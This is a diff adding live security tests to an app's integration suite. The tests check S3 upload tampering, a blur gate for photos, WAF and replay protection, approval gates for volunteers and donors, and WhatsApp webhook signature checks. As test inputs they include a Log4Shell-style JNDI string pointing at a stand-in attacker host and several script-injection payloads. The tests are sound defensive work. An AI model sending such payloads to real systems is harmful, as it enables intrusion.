@@ -13,6 +13,7 @@ import {
   AdminSetUserPasswordCommand,
   CognitoIdentityProviderClient,
 } from '@aws-sdk/client-cognito-identity-provider';
+import { HeadObjectCommand, S3Client } from '@aws-sdk/client-s3';
 import { GetSecretValueCommand, SecretsManagerClient } from '@aws-sdk/client-secrets-manager';
 import { Amplify } from 'aws-amplify';
 import { fetchAuthSession, signIn, signOut } from 'aws-amplify/auth';
@@ -38,7 +39,7 @@ const subs = new Map<string, string>();
 const opened = new Set<string>((process.env.LIVE_CLOSE ?? '').split(',').filter(Boolean));
 let JPEG: Uint8Array;
 
-async function makeUser(role: 'volunteer' | 'coordinator' | 'caretaker', attrs: Record<string, string> = {}) {
+async function makeUser(role: 'volunteer' | 'coordinator' | 'caretaker' | 'donor', attrs: Record<string, string> = {}) {
   const username = `fake-${role}-${RUN}-${created.length}@example.com`;
   const password = `Aa1!${randomBytes(18).toString('base64url')}`;
   await idp.send(
@@ -97,6 +98,28 @@ async function until<T>(what: string, f: () => Promise<T | undefined>, ms = 120_
     if (Date.now() > end) throw new Error(`timed out waiting for ${what}`);
     await new Promise((r) => setTimeout(r, 3000));
   }
+}
+
+type Upload = { url: string; fields: Record<string, string> };
+/** Presigned POST with fields overridden, for tampering tests. */
+async function postRaw(upload: Upload, body: Uint8Array | string, over: Record<string, string> = {}, type = 'image/jpeg') {
+  const form = new FormData();
+  for (const [k, v] of Object.entries({ ...upload.fields, ...over })) form.append(k, v);
+  form.append('file', new Blob([typeof body === 'string' ? body : Buffer.from(body)], { type }), 'photo.jpg');
+  return fetch(upload.url, { method: 'POST', body: form });
+}
+
+/** A report with a chosen photo body (for blur-gate tests). */
+async function reportWith(bytes: Uint8Array, at = RANCHI) {
+  const reportId = randomUUID();
+  const statusToken = randomBytes(32).toString('base64url');
+  const up = (await http('POST', '/reports/upload', { body: { reportId } })).body as unknown as { upload: Upload };
+  expect((await postRaw(up.upload, bytes)).status).toBe(204);
+  const sub = await http('POST', '/reports', { body: { reportId, statusToken, ...at, capturedAt: Date.now(), childConcern: false } });
+  expect(sub.status, JSON.stringify(sub.body)).toBe(200);
+  const ticketId = (sub.body as unknown as { ticketId?: string }).ticketId ?? reportId;
+  opened.add(ticketId);
+  return { reportId, ticketId, statusToken };
 }
 
 async function report(at = RANCHI, extra: Record<string, unknown> = {}) {
@@ -299,6 +322,85 @@ describe.skipIf(!live)('live system', () => {
     expect(res).toMatchObject({ status: 400, body: { error: 'INVALID_TAPS' } });
   });
 
+  it('SEC-02 S3 has no public write: anonymous PUT/POST, a changed key, a wrong type and an oversize file are all refused', async () => {
+    const reportId = randomUUID();
+    const { upload } = (await http('POST', '/reports/upload', { body: { reportId } })).body as unknown as { upload: Upload };
+    const key = upload.fields.key!;
+    expect(key).toBe(`raw/${reportId}.jpg`);
+    // Anonymous writes straight to the bucket.
+    // 400 when S3 refuses an unsigned request to an SSE-KMS bucket before the auth check, 403 otherwise: refused either way.
+    expect([400, 403]).toContain((await fetch(`${upload.url.replace(/\/$/, '')}/${key}`, { method: 'PUT', body: Buffer.from(JPEG) })).status);
+    const anon = new FormData();
+    anon.append('key', key);
+    anon.append('file', new Blob([Buffer.from(JPEG)], { type: 'image/jpeg' }));
+    expect([400, 403]).toContain((await fetch(upload.url, { method: 'POST', body: anon })).status);
+    // The signed policy pins the key, the type and the size.
+    expect((await postRaw(upload, JPEG, { key: `raw/${randomUUID()}.jpg` })).status).toBe(403);
+    expect((await postRaw(upload, '<script>alert(1)</script>', { 'Content-Type': 'text/html' }, 'text/html')).status).toBe(403);
+    expect((await postRaw(upload, new Uint8Array(2 * 1024 * 1024 + 1))).status).toBe(400); // EntityTooLarge
+    // Nothing was written, and nothing in the bucket can be read anonymously.
+    expect((await fetch(`${upload.url.replace(/\/$/, '')}/${key}`)).status).toBe(403);
+    await expect(new S3Client({}).send(new HeadObjectCommand({ Bucket: new URL(upload.url).hostname.split('.')[0], Key: key }))).rejects.toMatchObject({ name: 'NotFound' });
+  }, 60_000);
+
+  it('SEC-03 blur gate: an unreadable photo stops at blur (coordinator, no image shown); a good one is blurred and the raw copy deleted', async () => {
+    const bad = await reportWith(new TextEncoder().encode('not really a jpeg, just text'), { lat: RANCHI.lat + 0.02, lng: RANCHI.lng });
+    const c = await token(coord);
+    const v = await until('blur failure', async () => {
+      const x = (await http('GET', `/coordinator/tickets/${bad.ticketId}`, { auth: c })).body as unknown as { status?: string; escalationReason?: string; blurredImageUrl?: string | null };
+      return x.status === 'escalated' ? x : undefined;
+    });
+    expect(v).toMatchObject({ escalationReason: 'BLUR_FAILED', blurredImageUrl: null });
+    expect(JSON.stringify(v)).not.toMatch(/rawImageKey|raw\//);
+
+    const good = await reportWith(JPEG, { lat: RANCHI.lat - 0.02, lng: RANCHI.lng });
+    const g = await until('blurred copy', async () => {
+      const x = (await http('GET', `/coordinator/tickets/${good.ticketId}`, { auth: c })).body as unknown as { blurredImageUrl?: string };
+      return x.blurredImageUrl ? x : undefined;
+    });
+    expect(new URL(g.blurredImageUrl!).pathname).toMatch(/^\/blurred\//);
+    const bucket = new URL(g.blurredImageUrl!).hostname.split('.')[0];
+    await expect(new S3Client({}).send(new HeadObjectCommand({ Bucket: bucket, Key: `raw/${good.reportId}.jpg` }))).rejects.toMatchObject({ name: 'NotFound' });
+    expect((await fetch(`https://${bucket}.s3.ap-southeast-2.amazonaws.com/blurred/${good.reportId}.jpg`)).status).toBe(403); // only via a short presigned URL
+  }, 240_000);
+
+  it('SEC-04 abuse controls: WAF blocks a known exploit payload; a replayed report creates nothing new; a hijacked report id is refused', async () => {
+    expect((await fetch(`${API}/config`, { headers: { 'user-agent': '${jndi:ldap://attacker.invalid/a}' } })).status).toBe(403);
+    expect((await fetch(`${API}/config`)).status).toBe(200);
+    const x = await report({ lat: RANCHI.lat, lng: RANCHI.lng + 0.02 });
+    const again = await http('POST', '/reports', { body: { reportId: x.reportId, statusToken: x.statusToken, ...RANCHI, capturedAt: Date.now(), childConcern: false } });
+    expect(again).toMatchObject({ status: 200, body: { reportId: x.reportId } });
+    const hijack = await http('POST', '/reports', { body: { reportId: x.reportId, statusToken: randomBytes(32).toString('base64url'), ...RANCHI, capturedAt: Date.now(), childConcern: true } });
+    expect(hijack).toMatchObject({ status: 409, body: { error: 'REPORT_EXISTS' } });
+  }, 120_000);
+
+  it('SEC-05 status gate: pending volunteers and donors get nothing; approval opens access and revoking closes it again', async () => {
+    const pending = await makeUser('volunteer');
+    let t = await token(pending);
+    expect((await http('POST', '/volunteer/register', { auth: t, body: {} })).status).toBeLessThan(300);
+    expect((await http('GET', `/volunteer/tickets?near=${NEAR}`, { auth: t })).status).toBe(403);
+    const one = await http('GET', `/volunteer/tickets/${r.ticketId}`, { auth: t });
+    expect(one).toMatchObject({ status: 403, body: { error: 'NOT_APPROVED' } });
+    expect(JSON.stringify(one.body)).not.toMatch(/lat|lng/);
+    expect((await http('POST', `/volunteer/tickets/${r.ticketId}/accept`, { auth: t, body: {} })).status).toBe(403);
+
+    const c = await token(coord);
+    expect((await http('POST', `/coordinator/volunteers/${subs.get(pending)}/approve`, { auth: c, body: {} })).status).toBe(200);
+    t = await token(pending);
+    expect((await http('GET', `/volunteer/tickets?near=${NEAR}`, { auth: t })).status).toBe(200);
+    expect((await http('POST', `/coordinator/volunteers/${subs.get(pending)}/approve`, { auth: await token(coord), body: { approved: false } })).status).toBe(200);
+    t = await token(pending);
+    expect((await http('GET', `/volunteer/tickets?near=${NEAR}`, { auth: t })).status).toBe(403);
+
+    const donor = await makeUser('donor');
+    const d = await token(donor);
+    expect((await http('POST', '/donor/register', { auth: d, body: {} })).status).toBeLessThan(300);
+    expect((await http('POST', '/donor/listings/upload', { auth: d, body: { listingId: randomUUID() } })).body).toMatchObject({ error: 'NOT_APPROVED' });
+    expect((await http('GET', '/donor/listings', { auth: d })).status).toBe(403);
+    // A donor account is never a volunteer, whatever it calls.
+    expect((await http('GET', `/volunteer/tickets?near=${NEAR}`, { auth: d })).status).toBe(403);
+  }, 180_000);
+
   it('ST-07 bad input is refused at the edge', async () => {
     const bad = await fetch(`${API}/reports`, { method: 'POST', headers: { 'content-type': 'application/json' }, body: '{nope' });
     expect(bad.status).toBe(400);
@@ -317,6 +419,23 @@ describe.skipIf(!live)('live WhatsApp webhook', () => {
     expect((await fetch(o.WhatsAppWebhookUrl!, { method: 'POST', body, headers: { 'content-type': 'application/json' } })).status).not.toBe(200);
     const forged = 'sha256=' + createHmac('sha256', 'forged').update(body).digest('hex');
     expect((await fetch(o.WhatsAppWebhookUrl!, { method: 'POST', body, headers: { 'content-type': 'application/json', 'x-hub-signature-256': forged } })).status).not.toBe(200);
+  });
+
+  it('SEC-01 signature check: missing, wrong scheme, malformed, forged and tampered-body signatures all get 401', async () => {
+    const body = JSON.stringify({ object: 'whatsapp_business_account', entry: [] });
+    const post = (sig?: string, b = body) => fetch(o.WhatsAppWebhookUrl!, { method: 'POST', body: b, headers: { 'content-type': 'application/json', ...(sig ? { 'x-hub-signature-256': sig } : {}) } });
+    const forged = (b: string) => 'sha256=' + createHmac('sha256', 'not-the-app-secret').update(b).digest('hex');
+    for (const sig of [undefined, 'sha1=' + 'a'.repeat(40), 'sha256=zz', 'sha256=' + 'a'.repeat(63), forged(body)]) expect((await post(sig)).status, String(sig)).toBe(401);
+    expect((await post(forged(body), body + ' ')).status).toBe(401); // a signature for other bytes than were sent
+    expect((await post(forged('{}'), 'not json')).status).toBe(401); // checked before the body is parsed
+  });
+
+  it('SEC-01b subscription check refuses a wrong mode and an injected challenge, even with the right token', async () => {
+    const s = await new SecretsManagerClient({}).send(new GetSecretValueCommand({ SecretId: o.WhatsAppSecretName }));
+    const { verifyToken } = JSON.parse(s.SecretString!) as { verifyToken: string };
+    const get = (q: Record<string, string>) => fetch(`${o.WhatsAppWebhookUrl}?${new URLSearchParams(q)}`);
+    expect((await get({ 'hub.mode': 'unsubscribe', 'hub.verify_token': verifyToken, 'hub.challenge': '1' })).status).toBe(403);
+    expect((await get({ 'hub.mode': 'subscribe', 'hub.verify_token': verifyToken, 'hub.challenge': '<script>alert(1)</script>' })).status).toBe(403);
   });
 
   it('ST-21 answers the subscription check with the right verify token', async () => {
